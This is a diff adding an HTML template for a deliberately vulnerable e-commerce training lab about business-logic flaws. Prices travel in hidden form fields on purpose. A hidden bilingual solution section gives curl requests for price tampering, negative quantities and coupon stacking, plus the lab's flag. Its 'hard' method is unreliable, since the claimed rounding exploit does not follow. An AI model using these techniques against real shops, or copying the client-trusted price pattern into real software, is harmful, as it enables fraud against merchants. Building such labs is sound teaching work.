@@ -1,0 +1,255 @@
+{% extends "base.html" %}
+{% block title %}业务逻辑缺陷 – HackLabs{% endblock %}
+{% block content %}
+<div class="p-6 max-w-3xl mx-auto">
+  {% include '_lab_header.html' %}
+
+  {% with messages = get_flashed_messages(with_categories=true) %}
+    {% if messages %}{% for category, msg in messages %}
+      <div class="alert-{{ category if category in ['success','warning','error'] else 'success' }} mb-4 text-sm font-mono">{{ msg }}</div>
+    {% endfor %}{% endif %}
+  {% endwith %}
+
+  {% if flag %}
+  <div class="hl-card mb-4 border-l-4" style="border-left-color:#22c55e">
+    <div class="text-xs text-green-500 font-semibold mb-1">Flag</div>
+    <pre class="font-mono text-sm break-all" style="color:var(--hl-primary)">{{ flag }}</pre>
+  </div>
+  {% endif %}
+
+  <div class="hl-card mb-4">
+    <div class="flex items-center justify-between mb-4">
+      <h2 class="font-semibold text-sm" data-i18n="shop_catalog">产品目录</h2>
+      <span class="text-xs font-mono px-2 py-1 rounded" style="background:rgba(var(--hl-primary-rgb),.12);color:var(--hl-primary)">
+        <span data-i18n="shop_balance">余额:</span>
+        <strong>${{ '%.2f' | format(balance / 100) }}</strong>
+      </span>
+    </div>
+
+    <div class="grid grid-cols-1 gap-3 sm:grid-cols-3">
+      <!-- 产品 1 -->
+      <div class="rounded-lg p-4 flex flex-col gap-3" style="border:1px solid rgba(255,255,255,.1);background:rgba(255,255,255,.03)">
+        <div>
+          <div class="font-semibold text-sm" data-i18n="shop_prod1_name">HackLabs Pro 许可证</div>
+          <div class="text-xs text-gray-400 mt-0.5" data-i18n="shop_prod1_desc">所有实验的完整访问权限</div>
+        </div>
+        <div class="text-lg font-bold font-mono" style="color:var(--hl-primary)">$99.99</div>
+        <form method="POST" action="/shop/cart/add">
+          <input type="hidden" name="product_id" value="1">
+          <input type="hidden" name="price" value="9999">
+          <div class="flex items-center gap-2 mb-2">
+            <label class="text-xs text-gray-400" data-i18n="shop_qty">数量:</label>
+            <input type="number" name="qty" value="1" min="1"
+                   class="font-mono text-xs rounded px-2 py-1 w-16"
+                   style="background:rgba(255,255,255,.07);border:1px solid rgba(255,255,255,.12);color:inherit">
+          </div>
+          <button type="submit" class="btn-primary w-full justify-center text-xs py-1.5" data-i18n="shop_add_btn">加入购物车</button>
+        </form>
+      </div>
+
+      <!-- 产品 2 -->
+      <div class="rounded-lg p-4 flex flex-col gap-3" style="border:1px solid rgba(255,255,255,.1);background:rgba(255,255,255,.03)">
+        <div>
+          <div class="font-semibold text-sm" data-i18n="shop_prod2_name">零日漏洞利用工具包</div>
+          <div class="text-xs text-gray-400 mt-0.5" data-i18n="shop_prod2_desc">模拟漏洞利用框架</div>
+        </div>
+        <div class="text-lg font-bold font-mono" style="color:var(--hl-primary)">$49.99</div>
+        <form method="POST" action="/shop/cart/add">
+          <input type="hidden" name="product_id" value="2">
+          <input type="hidden" name="price" value="4999">
+          <div class="flex items-center gap-2 mb-2">
+            <label class="text-xs text-gray-400" data-i18n="shop_qty">数量:</label>
+            <input type="number" name="qty" value="1" min="1"
+                   class="font-mono text-xs rounded px-2 py-1 w-16"
+                   style="background:rgba(255,255,255,.07);border:1px solid rgba(255,255,255,.12);color:inherit">
+          </div>
+          <button type="submit" class="btn-primary w-full justify-center text-xs py-1.5" data-i18n="shop_add_btn">加入购物车</button>
+        </form>
+      </div>
+
+      <!-- 产品 3 -->
+      <div class="rounded-lg p-4 flex flex-col gap-3" style="border:1px solid rgba(255,255,255,.1);background:rgba(255,255,255,.03)">
+        <div>
+          <div class="font-semibold text-sm" data-i18n="shop_prod3_name">VPN 服务</div>
+          <div class="text-xs text-gray-400 mt-0.5" data-i18n="shop_prod3_desc">1 年匿名 VPN</div>
+        </div>
+        <div class="text-lg font-bold font-mono" style="color:var(--hl-primary)">$9.99</div>
+        <form method="POST" action="/shop/cart/add">
+          <input type="hidden" name="product_id" value="3">
+          <input type="hidden" name="price" value="999">
+          <div class="flex items-center gap-2 mb-2">
+            <label class="text-xs text-gray-400" data-i18n="shop_qty">数量:</label>
+            <input type="number" name="qty" value="1" min="1"
+                   class="font-mono text-xs rounded px-2 py-1 w-16"
+                   style="background:rgba(255,255,255,.07);border:1px solid rgba(255,255,255,.12);color:inherit">
+          </div>
+          <button type="submit" class="btn-primary w-full justify-center text-xs py-1.5" data-i18n="shop_add_btn">加入购物车</button>
+        </form>
+      </div>
+    </div>
+  </div>
+
+  <div class="hl-card mb-4">
+    <h2 class="font-semibold text-sm mb-3" data-i18n="shop_cart">购物车</h2>
+    {% if cart and cart|length > 0 %}
+    <ul class="space-y-1.5 font-mono text-xs mb-3">
+      {% for item in cart %}
+      <li class="flex justify-between">
+        <span class="text-gray-300">{{ item.name }} x{{ item.qty }}</span>
+        <span style="color:var(--hl-primary)">${{ '%.2f' | format((item.price * item.qty) / 100) }}</span>
+      </li>
+      {% endfor %}
+    </ul>
+    <div class="flex justify-between text-sm font-semibold border-t pt-2" style="border-color:rgba(255,255,255,.1)">
+      <span>小计</span>
+      <span style="color:var(--hl-primary)">${{ '%.2f' | format(cart_total / 100) }}</span>
+    </div>
+    {% if coupon_entries %}
+    <div class="mt-3 mb-3 rounded-lg p-3 text-xs font-mono" style="background:rgba(34,197,94,.06);border:1px solid rgba(34,197,94,.18)">
+      <div class="text-green-500 font-semibold mb-2">已应用优惠券</div>
+      <ul class="space-y-1">
+        {% for entry in coupon_entries %}
+        <li class="flex justify-between">
+          <span class="text-gray-300">{{ entry.code }}</span>
+          <span class="text-green-400">-{{ entry.pct }}%</span>
+        </li>
+        {% endfor %}
+      </ul>
+    </div>
+    {% endif %}
+    {% if discount %}
+    <div class="flex justify-between text-sm font-semibold mb-1">
+      <span>折扣</span>
+      <span class="text-green-400">-{{ discount }}%</span>
+    </div>
+    {% endif %}
+    <div class="flex justify-between text-sm font-semibold mb-3 {% if discount %}border-t pt-2{% endif %}" style="border-color:rgba(255,255,255,.1)">
+      <span data-i18n="shop_total">总计</span>
+      <span style="color:var(--hl-primary)">${{ '%.2f' | format(discounted_total / 100) }}</span>
+    </div>
+    {% else %}
+    <p class="text-xs text-gray-500 italic mb-3" data-i18n="shop_cart_empty">购物车为空。</p>
+    {% endif %}
+
+    <form method="POST" action="/shop/coupon" class="flex gap-2 mb-3">
+      <input type="text" name="code" placeholder="优惠券代码 (尝试 LABS50)"
+             class="font-mono text-xs rounded-lg px-3 py-2 flex-1"
+             style="background:rgba(255,255,255,.07);border:1px solid rgba(255,255,255,.12);color:inherit">
+      <button type="submit" class="btn-primary text-xs py-1.5 px-3" data-i18n="shop_apply_coupon">应用</button>
+    </form>
+    {% if discount %}
+    <div class="alert-success mb-3 text-xs font-mono">已应用折扣：{{ discount }}% 优惠</div>
+    {% endif %}
+
+    <div class="flex gap-2">
+      <form method="POST" action="/shop/checkout" class="flex-1">
+        <button type="submit" class="btn-primary w-full justify-center" data-i18n="shop_checkout">结账</button>
+      </form>
+      <form method="POST" action="/shop/cart/clear">
+        <button type="submit" class="text-xs px-3 py-2 rounded-lg transition"
+                style="border:1px solid rgba(255,255,255,.15);background:rgba(255,255,255,.05);cursor:pointer;color:inherit"
+                data-i18n="shop_clear_cart">清空</button>
+      </form>
+    </div>
+  </div>
+</div>
+
+<div id="resolution-data" class="hidden">
+  <div class="lang-content" data-lang="es">
+    <h3>简单 — 客户端价格操纵</h3>
+    <p>价格通过隐藏表单字段发送。服务器信任客户端提供的价格。</p>
+    <ol>
+      <li>检查“加入购物车”表单。 <code>price</code> 字段是一个隐藏输入，以分为单位。</li>
+      <li>使用 Burp Suite 拦截或使用 curl 修改价格：
+        <pre>curl -X POST http://localhost:5000/shop/cart/add \
+  -b "session=你的SESSION" \
+  -d "product_id=1&amp;price=1&amp;qty=1"</pre>
+      </li>
+      <li>将 <code>price</code> 设置为 1（1 分）。余额为 $1.00 时，结账成功。</li>
+      <li>Flag: <code>HL{bu51n355_l0g1c_0wn3d}</code></li>
+    </ol>
+
+    <h3>中等 — 负数量或优惠券叠加</h3>
+    <p>添加一个负数量的产品以减少总额，或多次使用同一优惠券。</p>
+    <ol>
+      <li>负数量减少总额：
+        <pre>curl -X POST http://localhost:5000/shop/cart/add \
+  -b "session=你的SESSION" \
+  -d "product_id=1&amp;qty=-1"</pre>
+      </li>
+      <li>或多次使用同一优惠券（50% + 50% = 100% 折扣）：
+        <pre>curl -X POST http://localhost:5000/shop/coupon -b "session=SESS" -d "code=LABS50"
+curl -X POST http://localhost:5000/shop/coupon -b "session=SESS" -d "code=LABS50"
+curl -X POST http://localhost:5000/shop/checkout -b "session=SESS"</pre>
+      </li>
+      <li>Flag: <code>HL{bu51n355_l0g1c_0wn3d}</code></li>
+    </ol>
+
+    <h3>困难 — 工作流绕过</h3>
+    <p>优惠券按会话跟踪，价格在服务器端验证。利用浮点数舍入或链式购物车操作。</p>
+    <ol>
+      <li>添加商品直到总额因整数截断而舍入 ≤ $1.00：
+        <pre>curl -X POST http://localhost:5000/shop/cart/add \
+  -b "session=SESS" \
+  -d "product_id=3&amp;qty=1"
+# 重复直到总额因溢出/舍入 ≤ 100 分</pre>
+      </li>
+      <li>链式：在请求之间清空购物车以重置状态并测试不同的向量：
+        <pre>curl -X POST http://localhost:5000/shop/cart/clear -b "session=SESS"</pre>
+      </li>
+      <li>Flag: <code>HL{bu51n355_l0g1c_0wn3d}</code></li>
+    </ol>
+
+    <h3>工具</h3>
+    <div><span class="tools-badge">Burp Suite</span> <span class="tools-badge">curl</span> <span class="tools-badge">DevTools</span></div>
+  </div>
+  <div class="lang-content" data-lang="en" style="display:none">
+    <h3>Easy — Client-side price manipulation</h3>
+    <p>The price is sent as a hidden form field. The server trusts the client-supplied price.</p>
+    <ol>
+      <li>Inspect the "Add to Cart" form. The <code>price</code> field is a hidden input with the price in cents.</li>
+      <li>Intercept with Burp Suite or use curl to modify the price:
+        <pre>curl -X POST http://localhost:5000/shop/cart/add \
+  -b "session=YOUR_SESSION" \
+  -d "product_id=1&amp;price=1&amp;qty=1"</pre>
+      </li>
+      <li>Set <code>price=1</code> (1 cent). With a $1.00 balance, checkout succeeds.</li>
+      <li>Flag: <code>HL{bu51n355_l0g1c_0wn3d}</code></li>
+    </ol>
+
+    <h3>Medium — Negative quantity or coupon stacking</h3>
+    <p>Add a product with a negative quantity to subtract from the total, or apply the same coupon multiple times.</p>
+    <ol>
+      <li>Negative quantity to reduce the total:
+        <pre>curl -X POST http://localhost:5000/shop/cart/add \
+  -b "session=YOUR_SESSION" \
+  -d "product_id=1&amp;qty=-1"</pre>
+      </li>
+      <li>Or apply the same coupon multiple times (50% + 50% = 100% off):
+        <pre>curl -X POST http://localhost:5000/shop/coupon -b "session=SESS" -d "code=LABS50"
+curl -X POST http://localhost:5000/shop/coupon -b "session=SESS" -d "code=LABS50"
+curl -X POST http://localhost:5000/shop/checkout -b "session=SESS"</pre>
+      </li>
+      <li>Flag: <code>HL{bu51n355_l0g1c_0wn3d}</code></li>
+    </ol>
+
+    <h3>Hard — Workflow bypass</h3>
+    <p>Coupons are tracked per-session and prices are server-validated. Use floating-point rounding or chain cart operations.</p>
+    <ol>
+      <li>Add items until the total rounds down to ≤ $1.00 via integer truncation:
+        <pre>curl -X POST http://localhost:5000/shop/cart/add \
+  -b "session=SESS" \
+  -d "product_id=3&amp;qty=1"
+# Repeat until total is ≤ 100 cents due to overflow/rounding</pre>
+      </li>
+      <li>Chain: clear the cart between requests to reset state and test different vectors:
+        <pre>curl -X POST http://localhost:5000/shop/cart/clear -b "session=SESS"</pre>
+      </li>
+      <li>Flag: <code>HL{bu51n355_l0g1c_0wn3d}</code></li>
+    </ol>
+
+    <h3>Tools</h3>
+    <div><span class="tools-badge">Burp Suite</span> <span class="tools-badge">curl</span> <span class="tools-badge">DevTools</span></div>
+  </div>
+</div>
+{% endblock %}
